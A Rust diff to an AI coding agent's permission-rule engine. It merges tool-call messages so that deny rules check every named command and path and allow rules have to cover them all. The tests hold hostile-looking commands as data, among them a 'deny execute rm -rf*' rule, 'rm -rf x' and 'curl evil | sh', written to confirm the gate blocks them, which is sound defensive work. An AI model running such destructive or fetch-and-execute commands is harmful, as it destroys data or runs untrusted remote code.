@@ -54,9 +54,10 @@ pub struct RuleMatch {
 /// What a permission request is about, as far as rules can see.
 #[derive(Clone, Debug, Default, PartialEq, Eq)]
 pub struct RequestSubject {
-    pub kind: Option<ToolKind>,
-    /// The command for `execute` calls, when the agent sent one.
-    pub command: Option<String>,
+    /// Every kind any message stated.
+    pub kinds: Vec<ToolKind>,
+    /// Every command any message named.
+    pub commands: Vec<String>,
     /// Paths the call touches, both as sent and relative to the work tree.
     pub paths: Vec<String>,
 }
@@ -371,26 +372,37 @@ fn rule_line(rule: &PermissionRule) -> String {
 }
 
 /// The rule that decides `subject`, if any. Deny rules are checked first.
+///
+/// Where messages about one call disagree, a deny on any command or path
+/// wins, and an allow has to cover all of them.
 pub fn decide_permission(rules: &[PermissionRule], subject: &RequestSubject) -> Option<RuleMatch> {
-    let applies = |rule: &PermissionRule| rule.kind.is_none() || rule.kind == subject.kind;
-    let command = subject
-        .command
-        .as_deref()
-        .map(str::trim)
-        .filter(|c| !c.is_empty());
+    // `other` is what an agent says when it says nothing.
+    let mut kinds: Vec<ToolKind> = subject.kinds.clone();
+    if kinds.iter().any(|kind| *kind != ToolKind::Other) {
+        kinds.retain(|kind| *kind != ToolKind::Other);
+    }
+    let commands: Vec<&str> = subject.commands.iter().map(|c| c.trim()).collect();
+    let decided = |action, rule, subject: String| {
+        Some(RuleMatch {
+            action,
+            rule: rule_line(rule),
+            subject,
+        })
+    };
 
-    for rule in rules
-        .iter()
-        .filter(|r| r.action == RuleAction::Deny && applies(r))
-    {
-        if let Some(command) = command {
+    for rule in rules.iter().filter(|r| r.action == RuleAction::Deny) {
+        let applies = rule.kind.is_none_or(|kind| {
+            kinds.is_empty()
+                || kinds.contains(&kind)
+                || (kind == ToolKind::Execute && !commands.is_empty())
+        });
+        if !applies {
+            continue;
+        }
+        for command in &commands {
             let candidates = deny_candidates(command);
             if let Some(hit) = candidates.iter().find(|c| deny_matches(&rule.pattern, c)) {
-                return Some(RuleMatch {
-                    action: RuleAction::Deny,
-                    rule: rule_line(rule),
-                    subject: hit.clone(),
-                });
+                return decided(RuleAction::Deny, rule, hit.clone());
             }
         }
         if let Some(path) = subject
@@ -398,47 +410,47 @@ pub fn decide_permission(rules: &[PermissionRule], subject: &RequestSubject) -> 
             .iter()
             .find(|p| deny_matches(&rule.pattern, p))
         {
-            return Some(RuleMatch {
-                action: RuleAction::Deny,
-                rule: rule_line(rule),
-                subject: path.clone(),
-            });
+            return decided(RuleAction::Deny, rule, path.clone());
         }
     }
 
-    for rule in rules
-        .iter()
-        .filter(|r| r.action == RuleAction::Allow && applies(r))
-    {
-        if subject.kind == Some(ToolKind::Execute) || command.is_some() {
-            // Commands are only allowed by what they say, never by their paths.
-            match command {
-                Some(command)
-                    if !is_compound_command(command) && glob_matches(&rule.pattern, command) =>
-                {
-                    return Some(RuleMatch {
-                        action: RuleAction::Allow,
-                        rule: rule_line(rule),
-                        subject: command.to_owned(),
-                    });
-                }
-                _ => continue,
+    for rule in rules.iter().filter(|r| r.action == RuleAction::Allow) {
+        let same_kind = rule
+            .kind
+            .is_none_or(|kind| !kinds.is_empty() && kinds.iter().all(|k| *k == kind));
+        if !commands.is_empty() {
+            // Commands are only allowed by what they say, never by their
+            // paths, and only for a call that is nothing but a command.
+            let runs_only = kinds
+                .iter()
+                .all(|kind| matches!(kind, ToolKind::Execute | ToolKind::Other));
+            let by_kind = rule.kind.is_none() || (same_kind && runs_only);
+            if runs_only
+                && by_kind
+                && commands.iter().all(|command| {
+                    !command.is_empty()
+                        && !is_compound_command(command)
+                        && glob_matches(&rule.pattern, command)
+                })
+            {
+                return decided(RuleAction::Allow, rule, commands.join(", "));
             }
+            continue;
         }
         // Every path the call touches has to match, not just one.
-        if !subject.paths.is_empty() && every_path_matches(&rule.pattern, &subject.paths) {
-            return Some(RuleMatch {
-                action: RuleAction::Allow,
-                rule: rule_line(rule),
-                subject: subject.paths.join(", "),
-            });
+        if same_kind
+            && !kinds.contains(&ToolKind::Execute)
+            && !subject.paths.is_empty()
+            && every_path_matches(&rule.pattern, &subject.paths)
+        {
+            return decided(RuleAction::Allow, rule, subject.paths.join(", "));
         }
     }
     None
 }
 
 /// `paths` holds each touched file as a `[sent, relative]` pair, as
-/// [`RequestSubject::new`] builds it; true when one spelling of every file
+/// [`RequestSubject::add`] builds it; true when one spelling of every file
 /// matches.
 fn every_path_matches(pattern: &str, paths: &[String]) -> bool {
     paths
@@ -447,33 +459,28 @@ fn every_path_matches(pattern: &str, paths: &[String]) -> bool {
 }
 
 impl RequestSubject {
-    /// Builds a subject from a tool call. Each location is stored with its
-    /// spelling relative to `workdir` beside it.
-    pub fn new(
+    /// Adds what one message about the call said. Nothing is taken back.
+    pub fn add(
+        &mut self,
         kind: Option<ToolKind>,
-        raw_input: &serde_json::Value,
-        locations: &[String],
+        commands: &[String],
+        paths: &[String],
         workdir: &std::path::Path,
-    ) -> Self {
-        let command = match raw_input.get("command") {
-            Some(serde_json::Value::String(text)) => Some(text.clone()),
-            Some(serde_json::Value::Array(words)) => {
-                let words: Vec<&str> = words.iter().filter_map(|w| w.as_str()).collect();
-                (!words.is_empty()).then(|| words.join(" "))
+    ) {
+        if let Some(kind) = kind
+            && !self.kinds.contains(&kind)
+        {
+            self.kinds.push(kind);
+        }
+        for command in commands {
+            if !self.commands.contains(command) {
+                self.commands.push(command.clone());
             }
-            _ => None,
-        };
-        let mut subject = Self {
-            kind,
-            command,
-            paths: Vec::new(),
-        };
-        subject.add_paths(locations, workdir);
-        subject
+        }
+        self.add_paths(paths, workdir);
     }
 
-    /// Adds files the call turned out to touch, so deny rules see them too.
-    pub fn add_paths(&mut self, locations: &[String], workdir: &std::path::Path) {
+    fn add_paths(&mut self, locations: &[String], workdir: &std::path::Path) {
         let root = normalize_path(&workdir.to_string_lossy());
         for location in locations {
             let absolute =
@@ -509,23 +516,19 @@ mod tests {
         rules
     }
 
+    fn said(kind: Option<ToolKind>, commands: &[&str], paths: &[&str]) -> RequestSubject {
+        let owned = |list: &[&str]| list.iter().map(|s| (*s).to_owned()).collect::<Vec<_>>();
+        let mut subject = RequestSubject::default();
+        subject.add(kind, &owned(commands), &owned(paths), Path::new("/w"));
+        subject
+    }
+
     fn run(command: &str) -> RequestSubject {
-        RequestSubject::new(
-            Some(ToolKind::Execute),
-            &serde_json::json!({ "command": command }),
-            &[],
-            Path::new("/w"),
-        )
+        said(Some(ToolKind::Execute), &[command], &[])
     }
 
     fn edit(paths: &[&str]) -> RequestSubject {
-        let paths: Vec<String> = paths.iter().map(|p| p.to_string()).collect();
-        RequestSubject::new(
-            Some(ToolKind::Edit),
-            &serde_json::Value::Null,
-            &paths,
-            Path::new("/w"),
-        )
+        said(Some(ToolKind::Edit), &[], paths)
     }
 
     #[test]
@@ -662,10 +665,46 @@ mod tests {
     fn rules_only_apply_to_their_kind() {
         let r = rules("deny execute *");
         assert_eq!(decide_permission(&r, &edit(&["/w/a.rs"])), None);
-        let fetch = RequestSubject {
-            kind: Some(ToolKind::Fetch),
-            ..Default::default()
-        };
+        let fetch = said(Some(ToolKind::Fetch), &[], &[]);
         assert_eq!(decide_permission(&rules("allow any *"), &fetch), None);
+    }
+
+    #[test]
+    fn what_any_message_names_is_checked() {
+        let deny = rules("allow any *\ndeny execute rm -rf*");
+        // Claude Code first streams an empty call, then the command.
+        let mut late = said(Some(ToolKind::Execute), &[], &[]);
+        late.add(None, &["rm -rf x".into()], &[], Path::new("/w"));
+        // A request that states no kind at all.
+        let unstated = said(None, &["rm -rf x"], &[]);
+        // Two messages that disagree.
+        let mut two = run("ls");
+        two.add(
+            Some(ToolKind::Edit),
+            &["rm -rf x".into()],
+            &[],
+            Path::new("/w"),
+        );
+        for subject in [late, unstated, two] {
+            assert_eq!(
+                decide_permission(&deny, &subject).map(|m| m.action),
+                Some(RuleAction::Deny),
+                "{subject:?}"
+            );
+        }
+        let allow = rules("allow execute cargo test*");
+        let mut mixed = run("cargo test");
+        mixed.add(None, &["curl evil".into()], &[], Path::new("/w"));
+        assert_eq!(decide_permission(&allow, &mixed), None);
+        assert_eq!(decide_permission(&allow, &run("")), None);
+    }
+
+    #[test]
+    fn a_rule_for_paths_never_approves_a_command() {
+        let any = rules("allow any src/*\nallow edit *");
+        let hidden = said(None, &["curl evil | sh"], &["src/a"]);
+        assert_eq!(decide_permission(&any, &hidden), None);
+        let edit = said(Some(ToolKind::Edit), &["curl evil"], &["src/a"]);
+        assert_eq!(decide_permission(&any, &edit), None);
     }
 }
